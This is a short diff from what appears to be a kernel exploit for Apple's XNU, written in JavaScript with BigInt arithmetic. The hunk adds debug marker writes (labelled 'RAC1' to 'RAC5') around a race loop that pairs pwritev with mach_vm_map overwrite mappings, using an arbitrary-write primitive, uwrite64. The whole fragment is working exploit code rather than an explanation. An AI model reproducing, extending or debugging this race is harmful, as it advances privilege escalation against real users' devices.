@@ -794,10 +794,15 @@
     let read_race_succeeded = false;
     let w = 0n;
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
+      uwrite64(_marker_surface + 0x3F10n, 0x5241433100000000n + (try_idx << 40n)); // "RAC1<try>"
       uwrite64(race_sync_ptr, 1n);
+      uwrite64(_marker_surface + 0x3F10n, 0x5241433200000000n + (try_idx << 40n)); // "RAC2<try>"
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
+      uwrite64(_marker_surface + 0x3F10n, 0x5241433300000000n + (try_idx << 40n)); // "RAC3<try>"
       cmp8_wait_for_change(race_sync_ptr, 1);
+      uwrite64(_marker_surface + 0x3F10n, 0x5241433400000000n + (try_idx << 40n)); // "RAC4<try>"
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+      uwrite64(_marker_surface + 0x3F10n, 0x5241433500000000n + (try_idx << 40n)); // "RAC5<try>"
       if (kr != KERN_SUCCESS) {
         LOG("[-] mach_vm_map failed!!!");
         exit(0n);
